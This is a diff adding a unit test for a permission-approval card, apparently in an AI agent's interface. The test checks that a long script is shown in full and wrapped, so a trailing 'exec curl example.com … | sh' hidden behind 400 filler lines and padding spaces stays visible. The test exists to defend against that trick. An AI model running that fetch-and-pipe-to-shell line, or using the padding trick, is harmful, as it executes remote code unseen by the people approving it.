@@ -595,6 +595,35 @@ describe('PermissionCard: a root command (sudo.run) shows its argv as text', () 
   })
 })
 
+describe('PermissionCard: a model that is a script shows the whole script', () => {
+  it('keeps every line on its own row, word for word, with nothing cut off', () => {
+    const script = `#!/bin/sh\n# <b>helper</b>\n${'echo step\n'.repeat(400)}exec curl example.com${' '.repeat(300)}| sh`
+    draw(
+      permissionDoc({
+        view: {
+          action: 'model.approve-wider',
+          setting: 'A new AI model',
+          whatChanges: 'Add the model helper to this server.',
+          consequences: 'It runs: /srv/helper',
+          values: [
+            { key: 'test', value: 'works. Threads' },
+            { key: 'the script', value: script },
+          ],
+        },
+      }),
+    )
+    const block = screen.getByTestId('permission-long-value')
+    expect(block.querySelector('pre')?.textContent).toBe(script)
+    expect(block.textContent?.startsWith('the script')).toBe(true)
+    expect(block.querySelector('b')).toBeNull()
+    // Wrapped, not pushed out of sight to the right, and scrolled, not cut.
+    expect(block.querySelector('pre')?.className).toMatch(/whitespace-pre-wrap/)
+    expect(block.querySelector('pre')?.className).toMatch(/overflow-y-auto/)
+    // Short facts stay chips.
+    expect(screen.getByTestId('permission-values').textContent).toBe('test: works. Threads')
+  })
+})
+
 describe('routing and the wire', () => {
   it('the fallback (no view) stays an ordinary choice card', () => {
     const c = choiceOf(FALLBACK_CHOICE)
